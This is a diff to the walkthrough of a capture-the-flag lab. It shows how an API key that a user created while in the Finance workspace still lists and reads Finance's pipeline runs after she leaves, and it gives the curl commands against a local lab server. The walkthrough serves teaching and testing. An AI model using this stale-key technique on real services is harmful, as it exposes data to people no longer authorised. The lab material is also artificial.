@@ -76,14 +76,26 @@ def _membership_caps(conn: sqlite3.Connection, user_id: str) -> dict[str, frozen
 
 ## Normal behaviour
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### Check that Finance is closed to her
 
 Mila is out of Finance, and her session knows it:
 
@@ -94,6 +106,8 @@ curl -s -o /dev/null -w '%{http_code}\n' "$PIPELYN/api/v1/workspaces/finance/pip
 ```text
 403
 ```
+
+### See what a new key may do
 
 The public API (`/public/v1`) takes API keys only. A key Mila creates today is limited to what she
 has today:
@@ -111,7 +125,11 @@ curl -s "$PIPELYN/public/v1/runs?workspace=finance" -H "Authorization: Bearer $N
 {"detail":"not a member of this workspace"}
 ```
 
-Delete the test key again:
+A new key sees Marketing and nothing else, as it should.
+
+### Delete the test key
+
+Clean up the key you just made:
 
 ```bash
 curl -s -X DELETE "$PIPELYN/api/v1/keys/$(jq -r .id <<<"$NEW")" -H "Authorization: Bearer $MILA" -o /dev/null -w '%{http_code}\n'
@@ -122,6 +140,8 @@ curl -s -X DELETE "$PIPELYN/api/v1/keys/$(jq -r .id <<<"$NEW")" -H "Authorizatio
 ```
 
 ## Exploit
+
+### List pipelines with the old key
 
 Mila's notes still hold the key she made for a quarterly reporting script while she was in
 Finance:
@@ -135,8 +155,11 @@ curl -s "$PIPELYN/public/v1/pipelines" -H "Authorization: Bearer $OLD_KEY" | jq 
 finance  month-end-close
 ```
 
-It was made for Finance, so it lists Finance's pipelines. Their runs carry results, and the latest month-end close has a
-sign-off reference:
+It was made for Finance, so it still lists Finance's pipelines, although Mila left.
+
+### Read Finance's latest run
+
+The runs of a pipeline carry its results, and the latest month-end close has a sign-off reference:
 
 ```bash
 curl -s "$PIPELYN/public/v1/runs?workspace=finance" -H "Authorization: Bearer $OLD_KEY" \
